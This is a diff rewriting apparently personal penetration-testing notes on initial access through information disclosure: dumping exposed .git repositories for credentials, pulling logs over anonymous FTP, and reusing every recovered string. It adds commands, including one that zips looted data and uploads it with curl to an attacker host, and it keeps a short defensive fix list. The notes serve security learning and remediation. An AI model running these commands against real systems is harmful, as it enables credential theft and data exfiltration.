@@ -1,36 +1,37 @@
-# Initial Access — Information Disclosure
+# Information Disclosure
 
-Observed on ~3 hosts. No exploit needed — the foothold came from data the target handed
-over for free: an exposed source repository, anonymous file access, and verbose logs.
+No exploit — the box handed me the foothold. ~3 boxes: an exposed source repo, anonymous
+file access, verbose logs.
 
-## Sources that paid off
+## The sources that paid off
 
-- **Exposed `.git` directory.** Dumped the repository, reconstructed history, and recovered
-  database credentials from committed files. Even **deleted** secrets were recoverable from
-  Git objects (`git log`/`git show` on an exfiltrated `.git`).
-- **Anonymous FTP.** Retrieved log files that exposed a sensitive application endpoint,
-  which in turn leaked SSH credentials.
-- **Verbose logs / config files.** A backup log inadvertently printed a root password in a
-  processing warning; application config files held plaintext DB and service credentials.
+```bash
+# exposed .git → reconstruct history, recover committed (even deleted) secrets
+git-dumper http://$TARGET/.git ./loot && git -C loot log -p | grep -i -A3 pass
+# anonymous FTP → pull logs/configs that leak endpoints or creds
+ftp $TARGET            # user: anonymous ; then `passive` + `get`
+# verbose logs / configs → plaintext DB and service creds, even a root password in a warning
+```
 
-## Lessons learned
+## Habit
 
-- Compress and exfiltrate large artefacts (e.g. a `.git` dir via Python's `zipfile`) for
-  robust **offline** analysis rather than grepping through a fragile reverse shell.
-- Treat every recovered string as a candidate credential and try it everywhere — these
-  disclosures repeatedly chained into both lateral movement and root.
+Compress and exfiltrate large artefacts for **offline** analysis rather than grepping over a
+fragile shell:
 
-## Root cause
+```bash
+python3 -m zipfile -c loot.zip target.git && curl -F files=@loot.zip http://$KALI/
+```
 
-Sensitive artefacts (VCS metadata, logs, backups, config) left web-reachable or
-anonymously accessible, and secrets stored in plaintext inside them.
+Treat every recovered string as a credential and try it everywhere — these disclosures kept
+chaining into lateral movement and root.
 
-## Defensive remediation
+## Root cause & fix
 
-- **Keep VCS metadata out of web roots**; block `/.git` at the server and deploy from
-  build artefacts, not working trees.
-- **Disable anonymous FTP** (and prefer SFTP); scope access tightly.
-- **Scrub secrets from logs** and keep logs out of web-reachable paths; log at an
-  appropriate verbosity in production.
-- **No plaintext secrets at rest** — use a secrets manager and rotate anything exposed.
-- **Secret-scanning** in CI and on deployed artefacts to catch committed credentials.
+Sensitive artefacts (VCS metadata, logs, backups, config) left web-reachable or anonymous,
+with secrets in plaintext.
+
+**Fix (blue team):** block `/.git` and keep VCS metadata out of web roots; disable anonymous
+FTP (prefer SFTP); scrub secrets from logs and keep logs non-web-reachable; no plaintext
+secrets at rest; secret-scanning in CI.
+
+*— boaz*
